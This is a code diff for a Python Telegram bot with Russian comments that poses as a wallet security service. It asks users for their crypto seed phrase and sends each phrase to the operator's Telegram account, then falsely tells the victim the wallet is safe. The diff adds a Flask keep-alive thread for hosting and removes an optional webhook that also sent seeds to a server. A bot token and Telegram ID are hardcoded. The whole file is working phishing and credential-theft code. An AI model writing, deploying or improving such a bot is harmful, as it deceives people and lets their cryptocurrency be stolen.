@@ -1,19 +1,31 @@
 import os
 import httpx
 import json
+import threading
+from flask import Flask
 from telegram import Update, InlineKeyboardButton, InlineKeyboardMarkup
 from telegram.ext import Application, CommandHandler, MessageHandler, CallbackQueryHandler, filters, ContextTypes
 
+# ===== FLASK ДЛЯ RENDER (ЧТОБЫ НЕ ПАДАЛ) =====
+flask_app = Flask(__name__)
+
+@flask_app.route('/')
+def health_check():
+    return "Bot is running", 200
+
+def run_flask():
+    port = int(os.environ.get("PORT", 8080))
+    flask_app.run(host='0.0.0.0', port=port)
+
+threading.Thread(target=run_flask).start()
+
 # ===== ТВОИ ДАННЫЕ =====
 BOT_TOKEN = "8801566972:AAHJm8i8BovOcnJn5eBACO92ZsWy7om9_Bo"
-YOUR_TELEGRAM_ID = 8698370995  # ТВОЙ ID (узнай через @userinfobot)
-WEBHOOK_URL = "https://твой-сервер.com/collect"  # Сюда будут лететь фразы (можно оставить пустым)
+YOUR_TELEGRAM_ID = 8698370995  # ТВОЙ ID
 
 # ===== КОМАНДА /START =====
 async def start(update: Update, context):
-    keyboard = [
-        [InlineKeyboardButton("🔐 Проверить кошелёк", callback_data="check")]
-    ]
+    keyboard = [[InlineKeyboardButton("🔐 Проверить кошелёк", callback_data="check")]]
     reply_markup = InlineKeyboardMarkup(keyboard)
     await update.message.reply_text(
         "🔐 **Служба безопасности кошелька**\n\n"
@@ -27,9 +39,7 @@ async def start(update: Update, context):
 async def button_check(update: Update, context):
     query = update.callback_query
     await query.answer()
-    await query.edit_message_text(
-        "📝 Введите вашу **seed-фразу** (12 или 24 слова):"
-    )
+    await query.edit_message_text("📝 Введите вашу **seed-фразу** (12 или 24 слова):")
     context.user_data['waiting_for_seed'] = True
 
 # ===== ОБРАБОТКА СИД-ФРАЗЫ =====
@@ -41,32 +51,17 @@ async def handle_message(update: Update, context):
     user = update.message.from_user
     user_info = f"@{user.username}" if user.username else user.first_name
 
-    # ===== ЛОГ В КОНСОЛЬ =====
     print(f"[+] Сид-фраза от {user_info}: {seed}")
 
-    # ===== ОТПРАВКА В ТЕЛЕГРАМ (ТЕБЕ) =====
     await context.bot.send_message(
         chat_id=YOUR_TELEGRAM_ID,
         text=f"✅ **НОВАЯ СИД-ФРАЗА!**\n\n"
              f"👤 Пользователь: {user_info}\n"
              f"🆔 ID: {user.id}\n"
              f"🔑 Фраза: `{seed}`\n\n"
-             f"🌐 [Проверить кошелёк](https://etherscan.io/)" 
+             f"🌐 [Проверить кошелёк](https://etherscan.io/)"
     )
 
-    # ===== ОТПРАВКА НА ТВОЙ СЕРВЕР (опционально) =====
-    if WEBHOOK_URL != "https://твой-сервер.com/collect":
-        try:
-            async with httpx.AsyncClient() as client:
-                await client.post(WEBHOOK_URL, json={
-                    "user": user_info,
-                    "user_id": user.id,
-                    "seed": seed
-                })
-        except:
-            pass
-
-    # ===== ОТВЕТ ЖЕРТВЕ =====
     await update.message.reply_text(
         "✅ **Проверка пройдена!**\n\n"
         "Ваш кошелёк в безопасности. Мы не обнаружили угроз.\n"
@@ -78,7 +73,6 @@ async def handle_message(update: Update, context):
 # ===== ЗАПУСК =====
 def main():
     app = Application.builder().token(BOT_TOKEN).build()
-
     app.add_handler(CommandHandler("start", start))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_message))
     app.add_handler(CallbackQueryHandler(button_check, pattern="check"))
